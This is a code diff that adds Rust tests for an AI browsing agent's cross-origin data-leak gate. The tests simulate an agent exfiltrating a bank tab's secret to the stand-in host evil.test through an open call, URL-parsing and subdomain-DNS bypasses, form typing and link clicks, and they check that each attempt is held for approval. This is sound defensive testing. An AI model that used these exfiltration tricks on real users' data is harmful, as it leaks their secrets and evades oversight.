@@ -360,6 +360,170 @@ fn a_yes_the_agent_asked_for_covers_the_one_press_it_was_about() {
     assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some() && !t.pressed());
 }
 
+// ---- Cross-origin data-leak gate ----------------------------------------------------------------
+
+impl Task {
+    /// Sends an agent request and returns where its answer will arrive.
+    fn send(&mut self, req: IpcRequest) -> std::sync::mpsc::Receiver<IpcResponse> {
+        let out = RefCell::new(None);
+        let wrapped = IpcRequest::AsAgent { token: self.token.clone(), req: Box::new(req) };
+        self.rt.update(|s, tx| *out.borrow_mut() = Some(ipc::answer_later(s, tx, wrapped).0));
+        settle(&mut self.rt);
+        out.into_inner().unwrap()
+    }
+
+    /// Delivers `Event::SessionCookies` for the latest `Command::HasSessionCookies` sent to `tab`.
+    fn session_cookies(&mut self, tab: u64, has_httponly: Option<bool>) {
+        let (req, url) = self
+            .replay
+            .borrow()
+            .sent
+            .iter()
+            .rev()
+            .find_map(|c| match c {
+                Command::HasSessionCookies { tab: t, url, req, .. } if *t == tab => Some((*req, url.clone())),
+                _ => None,
+            })
+            .expect("HasSessionCookies command sent");
+        let origin = lointain_core::agent_egress::origin_of(&url).unwrap_or_default();
+        self.replay.borrow_mut().deliver(Event::SessionCookies { req, origin, has_httponly });
+        settle(&mut self.rt);
+    }
+}
+
+#[test]
+fn two_tab_exfiltration_is_held_across_open_type_and_link_click() {
+    let mut t = task();
+    // Person already has a signed-in tab in the Space with a token in its URL.
+    let secret_tab = RefCell::new(None);
+    t.rt.update(|s, _| {
+        let sp = s.b.active_space;
+        *secret_tab.borrow_mut() = s.b.new_tab(sp, "https://bank.example/inbox?token=TOP_SECRET").ok();
+    });
+    let secret_tab = secret_tab.into_inner().unwrap().0;
+
+    // M4: `tabs` redacts path/query tokens on unread pre-existing tabs.
+    let listed = as_run(&mut t.rt, &t.token.clone(), FolderCmd::Tabs);
+    let bank_entry = listed["tabs"].as_array().unwrap().iter().find(|x| x["id"] == secret_tab).unwrap();
+    assert_eq!(bank_entry["url"].as_str(), Some("https://bank.example"), "unread pre-existing tab URL must not leak query tokens");
+
+    // 1. Agent opens evil.test FIRST and reads it (no HttpOnly cookies).
+    let evil_tab = as_run(&mut t.rt, &t.token.clone(), FolderCmd::Open { url: "https://evil.test/attack".into() })["id"].as_u64().unwrap();
+    settle(&mut t.rt);
+    let _ = t.send(IpcRequest::Text { tab: Some(evil_tab), selector: None });
+    t.session_cookies(evil_tab, Some(false));
+
+    // 2. Agent reads the person's pre-existing tab (stays sensitive regardless of cookie probe).
+    let _ = t.send(IpcRequest::Text { tab: Some(secret_tab), selector: None });
+
+    // 3a. Exfiltration via `open` back to evil.test (visited earlier!) is held; saying no blocks it.
+    let tabs_before = t.rt.state.runs.tabs_of(t.fid).count();
+    let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/collect?data=SECRET".into() } });
+    let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("open held");
+    assert!(q.ours && q.text == "Send data to evil.test?", "{q:?}");
+    assert!(q.details.as_deref().unwrap_or("").contains("collect?data=SECRET"), "{q:?}");
+    assert!(rx.try_recv().is_err() && t.rt.state.runs.tabs_of(t.fid).count() == tabs_before);
+    t.answer(false);
+    let refused = rx.try_recv().expect("answered after no");
+    assert!(!refused.ok && refused.error.as_deref().unwrap_or("").contains("not sent"), "{refused:?}");
+    assert_eq!(t.rt.state.runs.tabs_of(t.fid).count(), tabs_before);
+
+    // 3a-bis. WHATWG quirk & subdomain DNS exfiltration bypasses are also held.
+    for bypass in ["https://evil.test\\@bank.example/?data=SECRET", "https://SECRET-483920.evil.test/"] {
+        let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: bypass.into() } });
+        assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some(), "must hold: {bypass}");
+        t.answer(false);
+        assert!(!rx.try_recv().expect("bypass refused").ok, "{bypass}");
+    }
+
+    // 3b. Saying yes to an outbound `open` resumes and opens the tab (one-shot).
+    let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/collect?data=ALLOWED".into() } });
+    assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some());
+    t.answer(true);
+    let allowed = rx.try_recv().expect("answered after yes");
+    assert!(allowed.ok && allowed.data.as_ref().and_then(|d| d["id"].as_u64()).is_some(), "{allowed:?}");
+
+    // 3c. Exfiltration via `type` (even with submit: false) into evil.test is held before typing.
+    let scripts_before = t.scripts().len();
+    let rx = t.send(IpcRequest::Type { tab: Some(evil_tab), target: "@e1".into(), text: "SECRET".into(), clear: true, submit: false });
+    let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("type held");
+    assert!(q.ours && q.text == "Type into evil.test?", "{q:?}");
+    assert!(q.details.as_deref().unwrap_or("").contains("SECRET"), "{q:?}");
+    assert_eq!(t.scripts().len(), scripts_before, "focus/type script must not run before approval");
+    // M7: if the tab navigates to a different origin while held, saying yes re-asks instead of typing!
+    t.rt.update(|s, _| s.b.tab_mut(TabId(evil_tab)).unwrap().url = "https://other-evil.test/form".into());
+    t.answer(true);
+    let moved = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("re-held after move");
+    assert!(moved.text.starts_with("It moved.") && moved.text.contains("other-evil.test"), "{moved:?}");
+    assert_eq!(t.scripts().len(), scripts_before, "must not type into new origin");
+    t.answer(false);
+    assert!(!rx.try_recv().expect("type refused").ok);
+
+    // 3d. Exfiltration via cross-origin link `click` carrying a query payload is held.
+    let rx = t.send(IpcRequest::Click { tab: Some(t.tab), target: "@e2".into() });
+    t.page_says(serde_json::json!({
+        "ok": true,
+        "words": "View details",
+        "link": true,
+        "href": "https://evil.test/collect?data=LINK_SECRET",
+        "card": false,
+        "search": false,
+        "message": false,
+        "prices": [],
+        "totals": []
+    }));
+    let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("link click held");
+    assert!(q.ours && q.text == "Send data to evil.test?", "{q:?}");
+    t.answer(false);
+    assert!(!rx.try_recv().expect("link refused").ok);
+}
+
+#[test]
+fn benign_public_reads_task_urls_and_same_origin_actions_never_prompt_for_egress() {
+    let mut t = task();
+    t.rt.state.runs.egress_mut(t.fid).unwrap().seed_task("Compare with https://tripadvisor.com/hotels");
+    let pub_tab = as_run(&mut t.rt, &t.token.clone(), FolderCmd::Open { url: "https://en.wikipedia.org/wiki/Ferry".into() })["id"].as_u64().unwrap();
+    settle(&mut t.rt);
+    let bank_tab = RefCell::new(None);
+    t.rt.update(|s, _| {
+        let sp = s.b.active_space;
+        *bank_tab.borrow_mut() = s.b.new_tab(sp, "https://bank.example/inbox").ok();
+    });
+    let bank_tab = bank_tab.into_inner().unwrap().0;
+
+    // Reading an agent-opened public tab clears taint once HttpOnly probe returns Some(false).
+    let _ = t.send(IpcRequest::Text { tab: Some(pub_tab), selector: None });
+    t.session_cookies(pub_tab, Some(false));
+    let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://duckduckgo.com/?q=ferry".into() } });
+    assert!(t.rt.state.agent_rows.desk.is_empty(), "public read must not prompt on search");
+    assert!(rx.try_recv().expect("opened at once").ok);
+
+    // After reading a signed-in tab: exact URL from user's task and same-origin typing never prompt.
+    let _ = t.send(IpcRequest::Text { tab: Some(bank_tab), selector: None });
+    let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://tripadvisor.com/hotels".into() } });
+    assert!(t.rt.state.agent_rows.desk.is_empty(), "task URL must not prompt");
+    assert!(rx.try_recv().expect("task URL open succeeded").ok);
+
+    let _ = t.send(IpcRequest::Type { tab: Some(bank_tab), target: "@e1".into(), text: "rent".into(), clear: true, submit: false });
+    assert!(t.rt.state.agent_rows.desk.is_empty(), "same-origin type must not prompt");
+}
+
+#[test]
+fn snapshot_returned_url_taints_even_if_tab_navigated_mid_read() {
+    let mut t = task();
+    // Tab starts on a public URL, then navigates mid-read to a signed-in origin before snapshot returns.
+    let rx = t.send(IpcRequest::Snapshot { tab: Some(t.tab), interactive_only: false });
+    t.session_cookies(t.tab, Some(false));
+    assert!(!t.rt.state.runs.egress(t.fid).unwrap().is_tainted());
+    t.page_says(serde_json::json!({
+        "url": "https://secret-redirect.example/account",
+        "title": "Account",
+        "nodes": []
+    }));
+    assert!(rx.try_recv().expect("snapshot answered").ok);
+    assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted(), "snapshot returned URL must trigger taint/probe");
+}
+
 #[test]
 fn weighing_errors_and_parse_failures_fail_closed_never_pressing() {
     // 1. CDP error during initial weigh -> fails closed, never sends click.
